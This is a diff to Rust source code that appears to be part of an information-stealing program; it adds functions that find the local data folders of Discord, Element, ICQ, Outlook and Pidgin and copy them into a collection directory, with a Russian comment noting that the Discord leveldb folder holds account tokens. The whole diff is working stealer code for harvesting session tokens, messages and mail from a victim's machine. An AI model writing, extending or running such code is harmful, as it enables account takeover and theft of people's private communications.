@@ -111,4 +111,73 @@ fn skype(base: &PathBuf) -> String {
 fn discord(base: &PathBuf) -> String {
     let mut out = String::new();
     let roaming = dirs::data_dir().unwrap_or_default();
-    // Discord токены в leveldb: %AP
+    // Discord токены в leveldb: %APPDATA%\discord\Local Storage\leveldb
+    let p = roaming.join("discord").join("Local Storage").join("leveldb");
+    if p.exists() {
+        let dest = base.join(format!("discord_ldb_{}", unique_suffix(&p)));
+        if copy_dir_recursive(&p, &dest).is_ok() {
+            out.push_str(&format!("\n[messenger] Discord tokens -> {}", dest.display()));
+        }
+    }
+    // также кэш
+    let p2 = roaming.join("discord").join("Cache");
+    if p2.exists() {
+        let dest = base.join(format!("discord_cache_{}", unique_suffix(&p2)));
+        let _ = copy_dir_recursive(&p2, &dest);
+    }
+    out
+}
+
+fn element(base: &PathBuf) -> String {
+    let mut out = String::new();
+    let roaming = dirs::data_dir().unwrap_or_default();
+    for p in [roaming.join("Element"), roaming.join("Riot")] {
+        if p.exists() {
+            let dest = base.join(format!("element_{}", unique_suffix(&p)));
+            if copy_dir_recursive(&p, &dest).is_ok() {
+                out.push_str(&format!("\n[messenger] Element -> {}", dest.display()));
+                break;
+            }
+        }
+    }
+    out
+}
+
+fn icq(base: &PathBuf) -> String {
+    let mut out = String::new();
+    let roaming = dirs::data_dir().unwrap_or_default();
+    let p = roaming.join("ICQ");
+    if p.exists() {
+        let dest = base.join(format!("icq_{}", unique_suffix(&p)));
+        if copy_dir_recursive(&p, &dest).is_ok() {
+            out.push_str(&format!("\n[messenger] ICQ -> {}", dest.display()));
+        }
+    }
+    out
+}
+
+fn outlook(base: &PathBuf) -> String {
+    let mut out = String::new();
+    let local = dirs::data_local_dir().unwrap_or_default();
+    let p = local.join("Microsoft").join("Outlook");
+    if p.exists() {
+        let dest = base.join(format!("outlook_{}", unique_suffix(&p)));
+        if copy_dir_recursive(&p, &dest).is_ok() {
+            out.push_str(&format!("\n[messenger] Outlook -> {}", dest.display()));
+        }
+    }
+    out
+}
+
+fn pidgin(base: &PathBuf) -> String {
+    let mut out = String::new();
+    let roaming = dirs::data_dir().unwrap_or_default();
+    let p = roaming.join(".purple");
+    if p.exists() {
+        let dest = base.join(format!("pidgin_{}", unique_suffix(&p)));
+        if copy_dir_recursive(&p, &dest).is_ok() {
+            out.push_str(&format!("\n[messenger] Pidgin -> {}", dest.display()));
+        }
+    }
+    out
+}
